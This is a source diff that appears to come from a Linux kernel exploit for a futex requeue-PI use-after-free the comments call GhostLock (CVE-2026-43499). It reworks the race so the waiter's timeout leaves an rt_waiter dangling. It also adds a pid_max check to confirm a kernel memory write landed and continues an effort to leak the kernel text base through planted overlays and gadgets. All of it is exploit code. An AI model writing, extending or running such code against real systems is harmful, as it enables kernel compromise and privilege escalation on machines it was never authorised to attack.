@@ -789,6 +789,17 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
        * process if we survive. */
       uint64_t stext = 0;
       {
+        /* Independent write oracle: /proc/sys/kernel/pid_max is shell
+         * readable and its backing int sits at a known symbol, so a
+         * landed W1 there shows up without any boot_id semantics. */
+        char pm[32];
+        int pfd = open("/proc/sys/kernel/pid_max", O_RDONLY | O_CLOEXEC);
+        ssize_t pn = pfd >= 0 ? read(pfd, pm, sizeof(pm) - 1) : -1;
+        if (pfd >= 0) close(pfd);
+        if (pn > 0) { pm[pn] = 0; }
+        pr_info("slide post-fire pid_max=%s\n", pn > 0 ? pm : "?");
+      }
+      {
         char buf[64];
         ssize_t n = -1;
         if (bootid_fd >= 0) {
@@ -838,14 +849,6 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
   }
 }
 
-/* Upstream GhostLock (CVE-2026-43499) choreography: the waiter is woken by a
- * SIGNAL, not by its own futex timeout. The signal return path
- * (handle_early_requeue_pi_wakeup -> signal_pending -> -ERESTARTNOINTR) is
- * what leaves pi_blocked_on dangling even though the requeue already
- * enqueued the waiter; the timeout path re-enters
- * rt_mutex_wait_proxy_lock/cleanup_proxy_lock and can clear it. */
-static void slide_alarm_handler(int sig) { (void)sig; }
-
 void *slide_waiter_thread(void *arg __attribute__((unused))) {
   int tid = (int)SYSCHK(syscall(SYS_gettid));
   atomic_store(&slide_waiter_tid, tid);
@@ -860,21 +863,16 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
     usleep(1000);
   }
 
-  {
-    struct sigaction sa;
-    memset(&sa, 0, sizeof(sa));
-    sa.sa_handler = slide_alarm_handler;
-    sigemptyset(&sa.sa_mask);
-    sigaction(SIGALRM, &sa, NULL);
-    sigset_t unblock;
-    sigemptyset(&unblock);
-    sigaddset(&unblock, SIGALRM);
-    pthread_sigmask(SIG_UNBLOCK, &unblock, NULL);
-  }
-  /* Long timeout: the wakeup must come from the parent's SIGALRM. */
+  /* 50ms futex timeout; the requeue lands ~20ms in, so the timeout
+   * cleanup races the requeue finalization and leaves the rt_waiter
+   * dangling on this thread's stack. */
   struct timespec timeout;
   SYSCHK(clock_gettime(CLOCK_MONOTONIC, &timeout));
-  timeout.tv_sec += 30;
+  timeout.tv_nsec += 50000000;
+  if (timeout.tv_nsec >= 1000000000) {
+    timeout.tv_sec++;
+    timeout.tv_nsec -= 1000000000;
+  }
 
   atomic_store(&slide_waiter_waiting, 1);
   errno = 0;
@@ -885,10 +883,8 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
    * -EWOULDBLOCK/-EAGAIN means we returned before the requeue ran (no
    * dangle). */
   pr_info("slide waiter futex returned ret=%ld errno=%d\n", wret, errno);
-  /* Upstream order: release the chain lock, restore the default handler,
-   * then plant the overlay on the now-dead futex frame. */
-  futex_op(&slide_f_pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
-  signal(SIGALRM, SIG_DFL);
+  /* Do NOT unlock f_pi_chain: the pi chain (owner blocked on it) is what
+   * keeps this task a pi-chain member while the overlay is planted. */
 
   /* Erase consumer (Q1, derived from the shipped kernel source): the
    * requeue path's rt_mutex_start_proxy_lock gets -EDEADLK from the
@@ -1098,10 +1094,6 @@ uint64_t slide_read_stext(void) {
  * waiter (the W1/W2 gadget pair). The boot_id readback happens in the
  * parent after the 15s park window. */
 void slide_child_leak_stext(void) {
-  sigset_t block;
-  sigemptyset(&block);
-  sigaddset(&block, SIGALRM);
-  pthread_sigmask(SIG_BLOCK, &block, NULL);
   pthread_t waiter;
   pthread_t owner;
   pthread_t consumer;
@@ -1114,6 +1106,7 @@ void slide_child_leak_stext(void) {
     usleep(1000);
   }
 
+  usleep(20000);
   errno = 0;
   long rq_ret = futex_op(&slide_f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1,
                          &slide_f_pi_target, 0);
@@ -1122,10 +1115,6 @@ void slide_child_leak_stext(void) {
    * formed; -EAGAIN/-EINVAL = the waiter's timeout won the race and
    * nothing dangles; 0/1 = requeue succeeded (no cycle seen). */
   pr_info("slide child requeue ret=%ld errno=%d\n", rq_ret, errno);
-  /* The requeue has enqueued the waiter; wake it by signal so it returns
-   * through the early path with pi_blocked_on still set. */
-  usleep(50000);
-  pthread_kill(waiter, SIGALRM);
 
   /* Park syscall-free instead of exiting: do_exit would tear down the
    * dangling pi chain and panic the boot, which would end a slide sweep.
